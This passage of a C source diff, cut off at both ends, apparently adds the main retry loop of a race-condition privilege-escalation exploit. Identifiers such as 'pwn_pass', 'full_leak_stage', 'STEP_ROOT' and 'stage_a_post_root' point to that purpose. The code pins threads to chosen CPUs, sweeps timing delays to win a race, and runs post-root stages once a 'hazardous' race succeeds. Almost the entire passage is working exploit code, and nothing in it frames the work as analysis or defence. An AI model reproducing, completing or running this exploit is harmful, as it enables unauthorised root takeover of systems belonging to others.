+				 payload_text);
+		if (marker_text != NULL && marker_text[0] != 0 &&
+		    strlen(marker_text) < sizeof(pwn_marker_path))
+			snprintf(pwn_marker_path, sizeof(pwn_marker_path), "%s",
+				 marker_text);
+	}
+	for (unsigned int pwn_pass = 0; pwn_pass < pwn_pass_count; pwn_pass++) {
+	for (unsigned int attempt_index = 0;
+	     attempt_index < sizeof(step_delays) / sizeof(step_delays[0]);
+	     attempt_index++) {
+		unsigned int total_attempt = pwn_pass * 32U + attempt_index;
+		bool used[8] = { false };
+		int old_cpu, morph_cpu, v_cpu, q_cpu;
+		struct full_leak_stage stage;
+		struct distinct_config config = base_config;
+		int error_number, queued = 0, thread_error;
+
+		old_cpu = choose_cpu(old_pref, 8, used);
+		morph_cpu = choose_cpu(morph_pref, 8, used);
+		v_cpu = choose_cpu(v_pref, 8, used);
+		q_cpu = choose_cpu(q_pref, 8, used);
+		if (old_cpu < 0 || morph_cpu < 0 || v_cpu < 0 || q_cpu < 0) {
+			fprintf(stderr, "STEP insufficient CPUs\n");
+			break;
+		}
+		full_init_leak_stage(&stage);
+		stage.aux_argument.cpu = 0;
+		stage.aux_argument.b_cpu = q_cpu;
+		config.attempts = 1U;
+		config.delay_us = step_delays[attempt_index];
+		config.port_offset = (uint16_t)(total_attempt * 32U);
+		fprintf(stderr,
+			"STEP attempt=%u delay=%u cpus old=%d morph=%d v=%d q=%d\n",
+			total_attempt, config.delay_us, old_cpu, morph_cpu, v_cpu,
+			q_cpu);
+		fflush(stderr);
+		fsync(2);
+		(void)pin_current_thread(0);
+		if (stage_a_done) {
+			stage_b_holder.tx = -1;
+			stage_b_holder.rx = -1;
+			error_number = make_window_holder(&stage_b_holder);
+			if (error_number != 0) {
+				fprintf(stderr,
+					"STEP holder pair setup failed errno=%d\n",
+					error_number);
+				fflush(stderr);
+				continue;
+			}
+			stage_b_holder_open = 1;
+			stage_b_prefill_bytes = 0;
+			stage_b_prefill_chunks = 0;
+			stage_b_prefill_triggered = 0;
+			distinct_dual_prefill_hook = stage_b_prefill_hook;
+		}
+		error_number = make_aux_pair(filter, &stage.aux);
+		if (error_number != 0) {
+			fprintf(stderr, "STEP aux pair failed errno=%d\n",
+				error_number);
+			for (;;) pause();
+		}
+		thread_error = pthread_create(&stage.aux_thread, NULL,
+					      full_leak_aux_thread,
+					      &stage.aux_argument);
+		if (thread_error != 0) {
+			fprintf(stderr, "STEP aux thread failed err=%d\n",
+				thread_error);
+			for (;;) pause();
+		}
+		stage.aux_started = true;
+		if (!distinct_wait_nonzero(&stage.aux_argument.ready,
+					   deadline_after_ms(BARRIER_TIMEOUT_MS)) ||
+		    atomic_load_explicit(&stage.aux_argument.error,
+					 memory_order_acquire) != 0) {
+			fprintf(stderr, "STEP aux L preparation failed\n");
+			for (;;) pause();
+		}
+		if (ioctl(stage.aux.rx, FIONREAD, &queued) != 0 || queued != 0) {
+			fprintf(stderr, "STEP aux queue ambiguous queued=%d\n",
+				queued);
+			for (;;) pause();
+		}
+		error_number = distinct_run_dual_race(&config, filter, old_cpu,
+						      morph_cpu, v_cpu, q_cpu,
+						      &stage.race);
+		if (error_number != 0) {
+			if (stage_b_holder_open)
+				stage_b_holder_release();
+			if (stage.aux_started) {
+				atomic_store_explicit(
+					&stage.aux_argument.phase, -1,
+					memory_order_release);
+				distinct_futex_wake(&stage.aux_argument.phase);
+				(void)pthread_join(stage.aux_thread, NULL);
+				stage.aux_joined = true;
+			}
+			if (stage.aux.tx >= 0)
+				(void)close(stage.aux.tx);
+			if (stage.aux.rx >= 0)
+				(void)close(stage.aux.rx);
+			fprintf(stderr, "STEP attempt=%u race_failed rc=%d\n",
+				total_attempt, error_number);
+			fflush(stderr);
+			fsync(2);
+			continue;
+		}
+		if (!stage.race.hazardous) {
+			if (stage_b_holder_open)
+				stage_b_holder_release();
+			fprintf(stderr, "STEP non-hazardous success\n");
+			for (;;) pause();
+		}
+		fprintf(stderr, "STEP_ROOT attempt=%u delay=%u stage=%d\n",
+			total_attempt, config.delay_us, stage_a_done ? 2 : 1);
+		fflush(stderr);
+		fsync(1);
+		fsync(2);
+		if (!stage_a_done) {
+			if (!stage_a_post_root(&stage, q_cpu)) {
+				fprintf(stderr, "STAGEA_POST_FAILED\n");
+				fflush(stderr);
+				for (;;) pause();
+			}
+			continue;
+		}
+		stage_b_post_root(&stage, q_cpu);
+		for (;;) pause();
+	}
+	}
+	fprintf(stderr, "armed failure: STEP_ALL_FAILED\n");
+	fflush(stderr);
+	fsync(2);
+	return 2;
+}
